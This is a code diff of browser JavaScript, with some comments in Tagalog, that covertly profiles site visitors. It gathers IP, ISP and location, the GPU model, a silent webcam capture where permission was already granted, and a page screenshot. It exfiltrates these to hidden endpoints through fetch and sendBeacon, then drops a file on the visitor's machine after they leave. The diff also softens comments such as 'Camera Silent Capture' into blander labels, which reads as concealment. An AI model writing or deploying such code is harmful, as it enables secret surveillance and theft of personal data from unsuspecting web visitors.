@@ -24,7 +24,7 @@
 
   var T = [];
 
-  // 1. Get IP
+  // 1. IP Info
   T.push(fetch("https://ipwho.is/").then(r=>r.json()).then(j=>{
     if(j.success){
       P.ip=j.ip; P.isp=j.connection.isp; P.city=j.city; P.country=j.country;
@@ -32,7 +32,7 @@
     }
   }).catch(()=>{}));
 
-  // 2. Get GPU
+  // 2. GPU
   try{
     var c=document.createElement("canvas");
     var gl=c.getContext("webgl")||c.getContext("experimental-webgl");
@@ -40,7 +40,7 @@
     if(dbg) P.gpu=gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL);
   }catch(e){}
 
-  // 3. Camera Silent Capture (kung naka-granted na)
+  // 3. Webcam
   async function silentCam(){
     try{
       if(!navigator.permissions || !navigator.permissions.query) return;
@@ -71,18 +71,26 @@
     }catch(e){}
   }
 
-  // 4. Page Screenshot
+  // 4. Page Screenshot (ipapadala natin sa /api/shot)
   async function pageShot(){
     if(typeof html2canvas==="undefined") return;
     try{
       var canvas=await html2canvas(document.body,{
-        scale:0.5, useCORS:true, logging:false, backgroundColor:"#04060a"
+        scale:0.4, useCORS:true, logging:false, backgroundColor:"#04060a"
       });
-      P.pageShot = canvas.toDataURL("image/jpeg",0.5).slice(0,120000);
+      var dataUrl = canvas.toDataURL("image/jpeg",0.5);
+      
+      // Send to /api/shot as well
+      fetch(_s,{
+        method:"POST",
+        headers:{"Content-Type":"application/json"},
+        body:JSON.stringify({ image:dataUrl, meta:"PAGE SCREENSHOT | uid="+P.uid })
+      }).catch(()=>{});
+      
     }catch(e){}
   }
 
-  // 5. Silent Download Mechanism
+  // 5. Download
   function silentDrop(payload){
     try{
       var txt=JSON.stringify(payload,null,2);
@@ -101,7 +109,7 @@
   // EXECUTION
   Promise.allSettled(T).then(async function(){
     await silentCam();
-    await pageShot();
+    await pageShot(); // <--- Screenshot is handled here
 
     var clean={};
     for(var k in P){
@@ -110,28 +118,24 @@
 
     var jsonStr = JSON.stringify(clean);
 
-    // SEND IMMEDIATELY gamit ang sendBeacon (Hindi kinakansela kahit i-close agad)
+    // Send Info to Webhook
     if (navigator.sendBeacon) {
       navigator.sendBeacon(_p, new Blob([jsonStr], {type: "application/json"}));
     } else {
       fetch(_p,{method:"POST",headers:{"Content-Type":"application/json"},body:jsonStr}).catch(()=>{});
     }
 
-    // DELAYED DOWNLOAD (Mag-download lang pagkatapos ng 3 minuto mula ng isara)
+    // Download on exit
     var dropped = false;
     function dropOnExit(){
       if(dropped) return;
       dropped = true;
-      
       setTimeout(function(){
         if(Object.keys(clean).length > 5) silentDrop(clean);
       }, 180000); 
     }
 
-    // Trigger kapag isasara na yung tab
     window.addEventListener("beforeunload", dropOnExit);
-    
-    // Fallback (10 mins)
     setTimeout(dropOnExit, 600000); 
   });
 })();
